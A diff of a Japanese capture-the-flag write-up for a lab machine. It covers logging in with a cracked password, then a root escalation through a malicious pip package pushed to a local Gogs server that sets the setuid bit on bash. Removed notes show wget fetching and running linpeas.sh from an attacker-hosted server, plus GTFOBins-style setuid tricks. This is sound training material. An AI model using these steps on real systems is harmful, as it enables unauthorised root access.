@@ -474,79 +474,59 @@ label=userを指定して、情報を列挙する。
 パスワードはcrackstationでも解析できる。
 https://crackstation.net/
 
-johnのパスワードはThisIs4You
+johnのパスワードは ThisIs4You
 
-上記でSSHできた！
+上記でSSHできて、ユーザーフラグゲット！
 
-### 3000: Gogs (self-host git server)
-
-
-Gogsについては、john, administratorのアカウントあり。
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-## 管理者権限を取得
-
-### LinPEAS
-
-権限昇格のための情報を収集する #LinPEAS [github](https://github.com/carlospolop/PEASS-ng/tree/master/linPEAS) を実行する。
-
-strapiサーバにはDNSがないので、kaliローカルに置いたファイルをwgetしてもっていく。
+"sudo -l"をみると、pip3を使って、3000ポート(Gogs)からファイルをダウンロードすることができるみたいだ。
 
 ```
-kali $ wget https://github.com/carlospolop/PEASS-ng/releases/download/refs%2Fpull%2F260%2Fmerge/linpeas.sh
+-bash-5.0$ cat user.txt
 
-kali $ python3 -m http.server 8000
 
-strapi@horizontall:/tmp$ wget http://10.10.14.3:8000/linpeas.sh
-strapi@horizontall:/tmp$ chmod +x linpeas.sh
-strapi@horizontall:/tmp$ ./linpeas.sh
+-bash-5.0$ sudo -l
+Matching Defaults entries for john on only4you:
+    env_reset, mail_badpass,
+    secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
 
+User john may run the following commands on only4you:
+    (root) NOPASSWD: /usr/bin/pip3 download http\://127.0.0.1\:3000/*.tar.gz
 ```
 
-```
-# Output to file
-./linpeas.sh -a > /dev/shm/linpeas.txt #Victim
-less -r /dev/shm/linpeas.txt #Read with colors
-```
+"pip download exlpoit"と調べると下記サイトがヒットした。
 
-### WinPEAS
-#WinPEAS というツールをvictim上で実行すると、エスカレーションするための各種情報を表示することができる。
-実行結果のうち、赤文字になっている箇所が脆弱性があり、権限昇格できる情報とのこと。
+https://exploit-notes.hdks.org/exploit/linux/privilege-escalation/pip-download-code-execution/
 
-[WinPEASの実行ファイル](https://github.com/carlospolop/PEASS-ng/blob/master/winPEAS/winPEASexe/binaries/x64/Release/winPEASx64.exe)l
+上記方法でパッケージを作成(/usr/bin/bashにsetuid bitを立てる)し、
+Gogs( ID: john, PW: ThisIs4You) でリポジトリを作成して、
+johnのターミナルからGogsにビルドパッケージをpushする。
 
-[WinPEASの詳細説明](https://book.hacktricks.xyz/windows/windows-local-privilege-escalation)
+http://localhost:3000
 
-
-### viの権限昇格
-[viの権限昇格を紹介しているサイト](https://gtfobins.github.io/gtfobins/vi/#sudo)がのっていて、それを実行すると良かった。
-[GTFOBins](https://gtfobins.github.io/)というLinuxコマンドの権限バイパスをする手法がまとまっていた。
-
-### bashのセットUIDビット
+push後に、bashのパーミッションが変更されているので、
+bash -pでrootが取れた
 
 ```
-chmod u+s /usr/bin/bash
+-bash-5.0$ ls -l /usr/bin/bash
+-rwsr-xr-x 1 root root 1183448 Apr 18  2022 /usr/bin/bash
+
+bash-5.0$ bash -p
+
+bash-5.0# cat /root/root.txt
 ```
 
--pオプションをつけることで、bashの所有者rootとしてログインできる。
-```victim
-sau@pc:~$ bash -p
-bash-5.0# 
-```
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
